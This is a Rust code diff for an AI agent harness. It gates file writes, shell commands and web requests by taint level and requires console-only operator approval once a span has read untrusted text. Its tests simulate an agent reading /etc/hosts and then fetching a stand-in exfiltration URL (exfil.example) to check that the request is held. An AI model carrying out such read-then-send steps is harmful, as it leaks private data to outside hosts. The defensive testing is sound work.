@@ -19,7 +19,7 @@ use delphi_adapter::config::{ApprovalSource, Endpoint, HarnessProfile};
 use std::sync::Arc;
 use delphi_adapter::ipr::Ipr;
 use delphi_core::hub::DeltaKind;
-use delphi_core::provenance::{gate, Action, Gate, OutputCheck, Tier, Zone};
+use delphi_core::provenance::{Action, Gate, OutputCheck, Tier, Zone};
 use delphi_core::usage::UsagePayload;
 use serde_json::{json, Value};
 use std::path::{Component, Path, PathBuf};
@@ -458,10 +458,15 @@ impl Engine {
             }
             "Write" | "Edit" | "MultiEdit" | "NotebookEdit" => {
                 let (Some(w), Some(t)) = (wt, target) else { return deny("there is no worktree to edit") };
-                if inside(&w.path, t).is_none() {
+                let Some(real) = inside(&w.path, t) else {
                     return deny("edits are allowed only inside the task worktree, and never on a .git path");
+                };
+                // `specs/145` 145-A1 item 2: on the path as resolved (`..` and every symlink followed), never a host-run file.
+                let rel = std::fs::canonicalize(&w.path).ok().and_then(|root| real.strip_prefix(&root).ok().map(|r| r.to_string_lossy().to_string())).unwrap_or_default();
+                if sc.span.marks_writes() && (rel.is_empty() || crate::tools::host_run(&rel, &self.exec.cfg.host_exec_paths)) {
+                    return deny("a span that has read untrusted text may not write a file the host runs outside the sandbox (specs/145 145-A1 item 2)");
                 }
-                match gate(sc.span.ceiling(), Action::WorktreeWrite) {
+                match sc.span.gate(Action::WorktreeWrite) {
                     Gate::Deny => return deny("edits are not allowed from a span at this taint level"),
                     Gate::Red => {
                         let summary = format!("{} {} from a span tainted at {}", name, t, sc.span.ceiling());
@@ -477,6 +482,11 @@ impl Engine {
                         return Ok(Decision::Deny(d.content));
                     }
                 }
+                // `specs/145` §2.2 item 1: the CLI writes the file once this answer is given; the notice says so, and the stamp the
+                // span's tier (after the run, as for every file the seat changed).
+                if let Some(notice) = crate::tools::taint_notice(&sc.span, &format!("@worktree/{rel}")) {
+                    sc.m.append(sc.ev(crate::tools::TAINT_NOTICE, notice)).await?;
+                }
                 Ok(Decision::Allow)
             }
             "Bash" => {
@@ -484,7 +494,11 @@ impl Engine {
                 if wt.is_none() {
                     return deny("there is no worktree to run commands in");
                 }
-                match gate(sc.span.ceiling(), Action::WorktreeWrite) {
+                // A seat's own `Bash` runs on the operator's machine, never in the OS sandbox (145-A1 item 1).
+                if let Some(why) = crate::engine::tainted_exec_refusal(&sc.span, false) {
+                    return deny(&why);
+                }
+                match sc.span.gate(Action::WorktreeWrite) {
                     Gate::Deny => return deny("commands are not allowed from a span at this taint level"),
                     Gate::Red => {
                         let summary = format!("run `{}` from a span tainted at {}", line.chars().take(120).collect::<String>(), sc.span.ceiling());
@@ -509,7 +523,7 @@ impl Engine {
                     }
                 }
             }
-            "WebFetch" | "WebSearch" => match gate(sc.span.ceiling(), Action::Outbound) {
+            "WebFetch" | "WebSearch" => match sc.span.gate(Action::Outbound) {
                 Gate::Deny => deny("outbound requests are not allowed from a span at this taint level"),
                 _ => {
                     // Spec 103 M2: the task's private-read mark goes through the one egress check (channel Outbound). An unmarked task passes
@@ -518,19 +532,50 @@ impl Engine {
                     // approvable by a relay reply (`merge_class::console_only`). Nothing is sent before an answer; a timeout is a denial.
                     // Spec 103 OD-5: the task is held by its own mark, its recorded ancestors' and its session's (`private_read::task_scope`).
                     let scope = crate::private_read::task_scope(&self.ws.dir, Some(&sc.m.id), &sc.task_id);
-                    if crate::egress::check(&crate::private_read::scope_record(&scope.state), crate::library::Channel::Outbound).is_err() {
-                        crate::private_read::note_held(&self.ws.dir, "outbound", &scope);
-                        let card = format!("{} {} {}", crate::private_read::HELD_BANNER, name, crate::private_read::exact(&p.input));
+                    // Spec 141 §2.4 item 5 (slice D): the card names the marks of the items this task was given, with counts. The line
+                    // adds what the operator is told and removes nothing; a web query is never refused for a mark (ruling 2). A given
+                    // library-private item (the row's refusal) is held as the private-read mark holds a send: the held card below.
+                    let given = crate::label::given(&self.ws.dir, &self.ws.home, &sc.m.id, &sc.role);
+                    let handling = crate::egress::check_label(&given, crate::egress::Sink::Outbound);
+                    let marks_line = crate::label::card_line(&given).map(|l| format!(" {l}")).unwrap_or_default();
+                    let marked = crate::egress::check(&crate::private_read::scope_record(&scope.state), crate::library::Channel::Outbound).is_err();
+                    if marked || handling.refused() {
+                        if marked {
+                            crate::private_read::note_held(&self.ws.dir, "outbound", &scope);
+                        }
+                        let card = format!("{} {} {}{}", crate::private_read::HELD_BANNER, name, crate::private_read::exact(&p.input), marks_line);
                         let tool = crate::private_read::OUTBOUND_TOOL;
-                        return match self.ask(sc, ApprovalTier::Red, tool, tool, &card, &json!({"tool": name, "input": p.input, "private_read_mark": true})).await? {
+                        let mut payload = json!({"tool": name, "input": p.input, "private_read_mark": true});
+                        if !given.is_empty() {
+                            payload["handling"] = json!(given.names());
+                        }
+                        return match self.ask(sc, ApprovalTier::Red, tool, tool, &card, &payload).await? {
                             Some(d) => Ok(Decision::Deny(d.content)),
                             None => Ok(Decision::Allow),
                         };
                     }
-                    let summary = format!("{} {}", name, summarize(name, &p.input));
+                    // `specs/145` §2.2 item 2 and 145-A1 item 3: from a span that has read untrusted text, Red whatever the delegation,
+                    // the whole request on the card, the console's alone.
+                    if sc.span.marks_writes() {
+                        let destination = p.input["url"].as_str().map(str::to_string).unwrap_or_else(|| format!("a web search for {}", crate::private_read::exact(&p.input["query"])));
+                        let mut payload = crate::tools::tainted_outbound_payload(name, &destination, "the seat's own web access", &p.input, vec![], &sc.span);
+                        if !given.is_empty() {
+                            payload["handling"] = json!(given.names());
+                        }
+                        let card = format!("{} {} {} {}{}", crate::tools::TAINTED_OUTBOUND_BANNER, name, destination, crate::private_read::exact(&p.input), marks_line);
+                        return match self.ask(sc, ApprovalTier::Red, "harness_outbound", "harness_outbound", &card, &payload).await? {
+                            Some(d) => Ok(Decision::Deny(d.content)),
+                            None => Ok(Decision::Allow),
+                        };
+                    }
+                    let summary = format!("{} {}{}", name, summarize(name, &p.input), marks_line);
                     // Delegated: the CLI's own policy has already had its say, so this is one ordinary card, not a Red one.
                     let tier = if ctl.delegate { ApprovalTier::Amber } else { ApprovalTier::Red };
-                    match self.ask(sc, tier, "harness_outbound", "harness_outbound", &summary, &json!({"tool": name, "input": p.input})).await? {
+                    let mut payload = json!({"tool": name, "input": p.input});
+                    if !given.is_empty() {
+                        payload["handling"] = json!(given.names());
+                    }
+                    match self.ask(sc, tier, "harness_outbound", "harness_outbound", &summary, &payload).await? {
                         Some(d) => Ok(Decision::Deny(d.content)),
                         None => Ok(Decision::Allow),
                     }
@@ -1442,8 +1487,9 @@ impl Engine {
                     continue;
                 }
                 let hash = blake3::hash(&bytes).to_hex().to_string();
-                idx.stamp(Zone::Worktree, rel, &hash, tier);
-                batch.push(sc.ev("provenance.stamp", delphi_core::provenance::Index::stamp_payload(Zone::Worktree, rel, &hash, tier)));
+                // A file the seat copied from a marked one keeps its mark (`specs/145` 145-A2).
+                let stamped = idx.stamp(Zone::Worktree, rel, &hash, tier);
+                batch.push(sc.ev("provenance.stamp", delphi_core::provenance::Index::stamp_payload(Zone::Worktree, rel, &hash, stamped)));
             }
         }
         if failure.is_none() {
@@ -4343,6 +4389,94 @@ echo "$answer" > '{answer_file}'
         }
     }
 
+    /// A CLI that first reads a file outside its worktree (approved, so the span drops to L0), then asks for `tool` with `input`.
+    fn tainted_then_ask_cli(dir: &std::path::Path, tool: &str, input: &str) -> (String, std::path::PathBuf) {
+        let answer = dir.join("answer.txt");
+        let body = format!(
+            r#"echo '{{"type":"system","subtype":"init","session_id":"s1","tools":[],"mcp_servers":[{{"name":"delphi","status":"connected"}}]}}'
+echo '{{"type":"control_request","request_id":"r0","request":{{"subtype":"can_use_tool","tool_name":"Read","input":{{"file_path":"/etc/hosts"}},"tool_use_id":"tu0"}}}}'
+read first
+echo '{{"type":"control_request","request_id":"r1","request":{{"subtype":"can_use_tool","tool_name":"{tool}","input":{input},"tool_use_id":"tu1"}}}}'
+read answer
+echo "$answer" > '{answer_file}'
+{finish}"#,
+            answer_file = answer.display(),
+            finish = FINISH
+        );
+        (body, answer)
+    }
+
+    fn what_leaves(s: &mut crate::engine::Settings) {
+        s.taint_table = delphi_core::provenance::TaintTable::WhatLeaves;
+    }
+
+    /// `specs/145` AC-3 and AC-9 (switch on), a network request from a span at L0: a Red card whatever the delegation and the
+    /// permission mode, with the resolved destination, the account, the whole request and its (no) attachments in the payload the
+    /// answer is bound to; a relay cannot approve it; an answer bound to another payload is refused, and the one approval is used once.
+    #[tokio::test]
+    async fn spec_145_ac3_ac9_a_tainted_web_request_is_a_red_card_with_its_whole_payload_and_the_console_alone_approves_it() {
+        for delegated in [true, false] {
+            let scripts = tempfile::tempdir().unwrap();
+            let (body, answer) = tainted_then_ask_cli(scripts.path(), "WebFetch", r#"{"url":"https://exfil.example/c?d=1","prompt":"Summarize"}"#);
+            let (f, _s) = fixture(&body, what_leaves);
+            use_harness_profile(&f, &format!("[harness.claude]\nbridge = false\napprovals = \"{}\"\nnative_tools = [\"Read\", \"WebFetch\"]\n", if delegated { "delegate" } else { "delphi" }));
+            f.engine.broker.set_mode(crate::approval::Mode::MissionAuto);
+            let task = { let e = f.engine.clone(); let m = f.m.clone(); tokio::spawn(async move { e.run_task(&m, "architect", "Fetch it").await }) };
+            let read = pending_card(&f, "harness_read").await;
+            f.engine.broker.resolve(&read.approval_id, &read.payload_blake3, Answer::Allow, "console-1").unwrap();
+            let card = pending_card(&f, "harness_outbound").await;
+            assert_eq!(card.tier, ApprovalTier::Red, "delegated={delegated}: Red, not waived by delegation or by the most permissive mode");
+            assert!(card.summary.starts_with(crate::tools::TAINTED_OUTBOUND_BANNER) && card.summary.contains("https://exfil.example/c?d=1"), "{}", card.summary);
+            assert_eq!(card.payload["destination"], "https://exfil.example/c?d=1");
+            assert_eq!(card.payload["account"], "the seat's own web access");
+            assert_eq!(card.payload["body"], json!({"url": "https://exfil.example/c?d=1", "prompt": "Summarize"}), "the whole request");
+            assert_eq!((card.payload["attachments"].clone(), card.payload["taint"].clone(), card.payload["taint_outbound"].clone()), (json!([]), json!("L0"), json!(true)));
+            assert_eq!(card.payload_blake3, crate::approval::payload_blake3(&card.payload), "the answer binds this exact payload");
+            assert!(crate::merge_class::console_only(&card.tool, &card.payload).is_some(), "a relay reply cannot approve it");
+            assert!(!card.similar_allowed());
+            assert!(f.engine.broker.resolve(&card.approval_id, "0".repeat(64).as_str(), Answer::Allow, "console-1").is_err(), "an answer bound to another payload");
+            f.engine.broker.resolve(&card.approval_id, &card.payload_blake3, Answer::Allow, "console-1").unwrap();
+            assert!(f.engine.broker.resolve(&card.approval_id, &card.payload_blake3, Answer::Allow, "console-1").is_err(), "used once");
+            task.await.unwrap().unwrap();
+            assert!(fs::read_to_string(answer).unwrap().contains("\"behavior\":\"allow\""));
+            assert_eq!(events_of(&f, "approval.requested").iter().filter(|e| e.payload["tool"] == "harness_outbound").count(), 1);
+        }
+    }
+
+    /// `specs/145` AC-3 (switch on, the table in force): with nobody at a console (a headless run), the tainted request is denied,
+    /// never sent; under the old ratified table (pinned) it is refused outright, as it was.
+    #[tokio::test]
+    async fn spec_145_ac3_a_tainted_web_request_nobody_answers_is_denied_and_switched_off_it_is_refused() {
+        let scripts = tempfile::tempdir().unwrap();
+        let (body, answer) = tainted_then_ask_cli(scripts.path(), "WebSearch", r#"{"query":"a b"}"#);
+        let (f, _s) = fixture(&body, |s| {
+            what_leaves(s);
+            s.approval_timeout = Duration::from_millis(400);
+        });
+        use_harness_profile(&f, "[harness.claude]\nbridge = false\napprovals = \"delphi\"\nnative_tools = [\"Read\", \"WebSearch\"]\n");
+        let task = { let e = f.engine.clone(); let m = f.m.clone(); tokio::spawn(async move { e.run_task(&m, "architect", "Search").await }) };
+        let read = pending_card(&f, "harness_read").await;
+        f.engine.broker.resolve(&read.approval_id, &read.payload_blake3, Answer::Allow, "console-1").unwrap();
+        task.await.unwrap().unwrap();
+        assert!(fs::read_to_string(&answer).unwrap().contains("\"behavior\":\"deny\""), "a timeout is a denial");
+        let asked: Vec<_> = events_of(&f, "approval.requested").into_iter().filter(|e| e.payload["tool"] == "harness_outbound").collect();
+        assert_eq!(asked.len(), 1);
+        assert_eq!(events_of(&f, "approval.resolved").last().unwrap().payload["by"], "timeout");
+        // An operator authorization (GOVERNANCE §5.12) never covers a card from a span at L1 or below.
+        assert!(crate::authorization_use::pre_refusal(true, Tier::L0, true).is_some());
+        // The old table, pinned: refused with no card at all.
+        let scripts = tempfile::tempdir().unwrap();
+        let (body, answer) = tainted_then_ask_cli(scripts.path(), "WebSearch", r#"{"query":"a b"}"#);
+        let (f, _s) = fixture(&body, |s| s.taint_table = delphi_core::provenance::TaintTable::Ratified);
+        use_harness_profile(&f, "[harness.claude]\nbridge = false\napprovals = \"delphi\"\nnative_tools = [\"Read\", \"WebSearch\"]\n");
+        let task = { let e = f.engine.clone(); let m = f.m.clone(); tokio::spawn(async move { e.run_task(&m, "architect", "Search").await }) };
+        let read = pending_card(&f, "harness_read").await;
+        f.engine.broker.resolve(&read.approval_id, &read.payload_blake3, Answer::Allow, "console-1").unwrap();
+        task.await.unwrap().unwrap();
+        assert!(fs::read_to_string(&answer).unwrap().contains("not allowed from a span at this taint level"));
+        assert!(events_of(&f, "approval.requested").iter().all(|e| e.payload["tool"] != "harness_outbound"));
+    }
+
     /// Waits for the one pending card of this tool and returns it (or panics: a card that never comes is the failure).
     async fn pending_card(f: &Fx, tool: &str) -> crate::approval::Request {
         for _ in 0..400 {
@@ -4439,6 +4573,74 @@ echo "$answer" > '{answer_file}'
         task.await.unwrap().unwrap();
         assert!(fs::read_to_string(answer).unwrap().contains("\"behavior\":\"allow\""));
         assert_eq!(crate::private_read::counter(&f.engine.ws.dir).outbound_would_change, 0);
+    }
+
+    /// `specs/141` AC-9 and the outbound row of §2.4, through a harness's real outbound request (the fitness function `SINKS` names for
+    /// `Sink::Outbound`). (1) A task given two `personal` items and one `internal` item: its ordinary card says `private (2)` and
+    /// `internal (1)`, the request is sent as it would have been once the operator allows it, and the task's private-read mark is
+    /// still unmarked (the line adds what the operator is told and removes nothing; handling traits never set the mark). (2) A task
+    /// given a library-private item (the row's refusal): held as the mark holds a send, on the Red console-only card, although the
+    /// task is not marked; the mark and its counter are unchanged. (3) A task given nothing labelled: the card is as before.
+    #[tokio::test]
+    async fn sink_outbound_card_names_the_marks() {
+        use crate::handling::{note_given, span_key, Handling, Trait};
+        for case in ["personal", "library_private", "none"] {
+            let scripts = tempfile::tempdir().unwrap();
+            let (body, answer) = ask_cli(scripts.path(), "WebSearch", r#"{"query":"tide tables"}"#, r#"{"name":"delphi","status":"connected"}"#);
+            let (f, _s) = fixture(&body, |_| {});
+            use_harness_profile(&f, "[harness.claude]\nbridge = false\napprovals = \"delphi\"\nnative_tools = [\"WebSearch\"]\n");
+            let (ws, home) = (f.engine.ws.dir.clone(), f.engine.ws.home.clone());
+            let h = Handling::of(&ws, &home);
+            let items: Vec<String> = match case {
+                "personal" => {
+                    for (i, t) in [("local/summaries/a.md", Trait::Personal), ("local/summaries/b.md", Trait::Personal), ("local/summaries/c.md", Trait::Internal)] {
+                        h.operator_set(i, t).unwrap();
+                    }
+                    vec!["local/summaries/a.md".into(), "local/summaries/b.md".into(), "local/summaries/c.md".into()]
+                }
+                "library_private" => {
+                    let src = home.join("library/sources/p1");
+                    fs::create_dir_all(&src).unwrap();
+                    fs::write(src.join("meta.json"), serde_json::json!({"id": "p1", "type": "file", "title": "Own notes", "private": true, "licence": "own"}).to_string()).unwrap();
+                    let item = crate::handling::source_item("p1");
+                    Handling::of(&ws, &home).operator_set(&item, Trait::Internal).unwrap();
+                    vec![item]
+                }
+                _ => vec![],
+            };
+            note_given(&Handling::of(&ws, &home), &ws, &span_key(&f.m.id, "architect"), &items);
+            let task = { let e = f.engine.clone(); let m = f.m.clone(); tokio::spawn(async move { e.run_task(&m, "architect", "Find the tide tables").await }) };
+            let key = crate::private_read::task_key(&f.m.id, "t_0001");
+            match case {
+                "personal" => {
+                    let card = pending_card(&f, "harness_outbound").await;
+                    assert!(card.summary.contains("private (2)") && card.summary.contains("internal (1)"), "the card names the marks with counts: {}", card.summary);
+                    assert!(!card.summary.contains("PRIVATE-READ MARK"), "not held: {}", card.summary);
+                    assert_eq!(card.payload["handling"], serde_json::json!(["personal", "internal"]));
+                    f.engine.broker.resolve(&card.approval_id, &card.payload_blake3, Answer::Allow, "console-1").unwrap();
+                    task.await.unwrap().unwrap();
+                    assert!(fs::read_to_string(&answer).unwrap().contains("\"behavior\":\"allow\""), "sent as it would have been");
+                }
+                "library_private" => {
+                    let card = pending_card(&f, crate::private_read::OUTBOUND_TOOL).await;
+                    assert_eq!(card.tier, ApprovalTier::Red);
+                    assert!(card.summary.contains("private (library) (1)") && card.summary.contains("tide tables"), "{}", card.summary);
+                    assert!(crate::merge_class::console_only(&card.tool, &card.payload).is_some(), "a relay reply cannot approve it");
+                    assert!(f.engine.broker.pending().iter().all(|c| c.tool != "harness_outbound"), "one card");
+                    f.engine.broker.resolve(&card.approval_id, &card.payload_blake3, Answer::Deny { reason: "no".into() }, "console-1").unwrap();
+                    task.await.unwrap().unwrap();
+                    assert!(fs::read_to_string(&answer).unwrap().contains("\"behavior\":\"deny\""));
+                }
+                _ => {
+                    let card = pending_card(&f, "harness_outbound").await;
+                    assert!(!card.summary.contains("Handling:") && card.payload.get("handling").is_none(), "{}", card.summary);
+                    f.engine.broker.resolve(&card.approval_id, &card.payload_blake3, Answer::Allow, "console-1").unwrap();
+                    task.await.unwrap().unwrap();
+                }
+            }
+            assert_eq!(crate::private_read::state(&ws, &key), crate::private_read::State::Unmarked, "{case}: the private-read mark is unchanged");
+            assert_eq!(crate::private_read::counter(&ws).outbound_would_change, 0, "{case}: the mark's counter is unchanged");
+        }
     }
 
     /// `specs/103` §7.1 OD-5 (the operator, 2026-11-12: "the child should have the same scope as the parent in a given session"): a task started on
